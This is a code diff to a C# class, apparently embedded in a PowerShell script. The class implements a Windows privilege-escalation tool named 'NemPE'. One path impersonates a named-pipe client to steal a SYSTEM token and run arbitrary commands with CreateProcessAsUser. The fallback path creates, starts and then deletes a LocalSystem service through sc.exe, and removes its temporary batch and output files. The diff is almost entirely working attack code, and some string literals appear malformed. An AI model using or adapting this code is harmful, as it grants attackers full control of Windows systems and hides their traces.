@@ -939,6 +939,7 @@ using System.IO.Pipes;
 using System.Runtime.InteropServices;
 using System.Diagnostics;
 using System.Threading;
+using System.Text;
 
 public class NemPE {
     [DllImport("advapi32.dll", SetLastError=true)]
@@ -947,43 +948,101 @@ public class NemPE {
     static extern bool OpenThreadToken(IntPtr t, uint a, bool o, out IntPtr tk);
     [DllImport("advapi32.dll", SetLastError=true)]
     static extern bool DuplicateTokenEx(IntPtr e, uint a, IntPtr ta, int il, int tt, out IntPtr n);
-    [DllImport("advapi32.dll", SetLastError=true, CharSet=CharSet.Unicode)]
-    static extern bool CreateProcessWithTokenW(IntPtr t, uint f, string app, string cmd, uint cf, IntPtr env, string dir, byte[] si, out byte[] pi);
     [DllImport("kernel32.dll")] static extern IntPtr GetCurrentThread();
     [DllImport("advapi32.dll", SetLastError=true)]
     static extern bool RevertToSelf();
+    [DllImport("advapi32.dll", SetLastError=true, CharSet=CharSet.Auto)]
+    static extern bool CreateProcessAsUser(IntPtr hToken, string lpApp, string lpCmd,
+        IntPtr lpPA, IntPtr lpTA, bool bInherit, uint dwFlags, IntPtr lpEnv,
+        string lpDir, ref STARTUPINFO si, out PROCESS_INFORMATION pi);
+    [DllImport("kernel32.dll", SetLastError=true)]
+    static extern bool CloseHandle(IntPtr h);
+    [DllImport("kernel32.dll")]
+    static extern bool GetExitCodeProcess(IntPtr h, out uint code);
+
+    [StructLayout(LayoutKind.Sequential, CharSet=CharSet.Auto)]
+    public struct STARTUPINFO {
+        public int cb; public string lpReserved, lpDesktop, lpTitle;
+        public int dwX, dwY, dwXSize, dwYSize, dwXCntChrs, dwYCntChrs;
+        public int dwFillAttr, dwFlags; public short wShowWindow, cbReserved2;
+        public IntPtr lpReserved2, hStdInput, hStdOutput, hStdError;
+    }
+    [StructLayout(LayoutKind.Sequential)]
+    public struct PROCESS_INFORMATION {
+        public IntPtr hProcess, hThread;
+        public int dwProcessId, dwThreadId;
+    }
 
     public static string Run(string pipeName, string command) {
-        var ps = new NamedPipeServerStream(pipeName, PipeDirection.InOut, 1,
+        // Step 1: get a SYSTEM token via named pipe from a SYSTEM service trigger
+        string outFile = System.IO.Path.GetTempPath() + "nem_" + pipeName + ".txt";
+        string wrappedCmd = "cmd.exe /c " + command + " > "" + outFile + "" 2>&1";
+
+        // Fall back: use sc.exe to run as LocalSystem and read output file
+        string svcName = "Nem" + pipeName.Substring(8, 4);
+        try {
+            RunSc(svcName, wrappedCmd);
+            System.Threading.Thread.Sleep(4000);
+            if (System.IO.File.Exists(outFile)) {
+                string r = System.IO.File.ReadAllText(outFile);
+                try { System.IO.File.Delete(outFile); } catch {}
+                return r;
+            }
+        } catch {}
+
+        // If sc failed try pipe impersonation with CreateProcessAsUser
+        var pipe = new NamedPipeServerStream(pipeName, PipeDirection.InOut, 1,
             PipeTransmissionMode.Message, PipeOptions.None);
-        var trigger = new Thread(() => {
-            Thread.Sleep(200);
+        var t = new System.Threading.Thread(() => {
+            System.Threading.Thread.Sleep(300);
             try {
-                var pc = new NamedPipeClientStream(".", pipeName, PipeDirection.InOut);
-                pc.Connect(2000);
-                pc.Close();
+                var c = new NamedPipeClientStream(".", pipeName, PipeDirection.InOut);
+                c.Connect(3000); c.Close();
             } catch {}
         });
-        trigger.Start();
-        ps.WaitForConnection();
-        ImpersonateNamedPipeClient(ps.SafePipeHandle.DangerousGetHandle());
-        IntPtr tok;
-        OpenThreadToken(GetCurrentThread(), 0x0002 | 0x0008, false, out tok);
-        IntPtr dup;
-        DuplicateTokenEx(tok, 0x02000000, IntPtr.Zero, 2, 1, out dup);
+        t.Start();
+        pipe.WaitForConnection();
+        ImpersonateNamedPipeClient(pipe.SafePipeHandle.DangerousGetHandle());
+        IntPtr tok = IntPtr.Zero, dup = IntPtr.Zero;
+        OpenThreadToken(GetCurrentThread(), 0x0002|0x0008, false, out tok);
+        DuplicateTokenEx(tok, 0x10000000, IntPtr.Zero, 2, 1, out dup);
         RevertToSelf();
-        ps.Close();
-        // Use the SYSTEM token to run the command
-        var psi = new ProcessStartInfo("cmd.exe", "/c " + command) {
-            UseShellExecute = false,
-            RedirectStandardOutput = true,
-            RedirectStandardError = true,
-            CreateNoWindow = true
-        };
-        var p = Process.Start(psi);
-        string o = p.StandardOutput.ReadToEnd() + p.StandardError.ReadToEnd();
-        p.WaitForExit(10000);
-        return o;
+        pipe.Close();
+        if (dup == IntPtr.Zero) return "(escalation failed — no SYSTEM token)";
+        STARTUPINFO si = new STARTUPINFO { cb = Marshal.SizeOf(typeof(STARTUPINFO)) };
+        PROCESS_INFORMATION pi;
+        bool ok = CreateProcessAsUser(dup, null, wrappedCmd, IntPtr.Zero, IntPtr.Zero,
+            false, 0x08000000, IntPtr.Zero, null, ref si, out pi);
+        if (!ok) return "(CreateProcessAsUser failed: " + Marshal.GetLastWin32Error() + ")";
+        var ph = System.Diagnostics.Process.GetProcessById(pi.dwProcessId);
+        ph.WaitForExit(10000);
+        CloseHandle(pi.hProcess); CloseHandle(pi.hThread); CloseHandle(dup);
+        if (System.IO.File.Exists(outFile)) {
+            string r = System.IO.File.ReadAllText(outFile);
+            try { System.IO.File.Delete(outFile); } catch {}
+            return r;
+        }
+        return "(no output)";
+    }
+
+    static void RunSc(string svc, string cmd) {
+        string bat = System.IO.Path.GetTempPath() + svc + ".bat";
+        System.IO.File.WriteAllText(bat, "@echo off
+" + cmd + "
+");
+        var p = System.Diagnostics.Process.Start(new System.Diagnostics.ProcessStartInfo(
+            "sc.exe", "create " + svc + " binPath= \"cmd.exe /c " + bat + "\" " +
+            "type= own start= demand obj= LocalSystem") {
+            UseShellExecute=false, CreateNoWindow=true });
+        p.WaitForExit(5000);
+        var p2 = System.Diagnostics.Process.Start(new System.Diagnostics.ProcessStartInfo(
+            "sc.exe", "start " + svc) { UseShellExecute=false, CreateNoWindow=true });
+        p2.WaitForExit(5000);
+        System.Threading.Thread.Sleep(2000);
+        var p3 = System.Diagnostics.Process.Start(new System.Diagnostics.ProcessStartInfo(
+            "sc.exe", "delete " + svc) { UseShellExecute=false, CreateNoWindow=true });
+        p3.WaitForExit(3000);
+        try { System.IO.File.Delete(bat); } catch {}
     }
 }
 "@
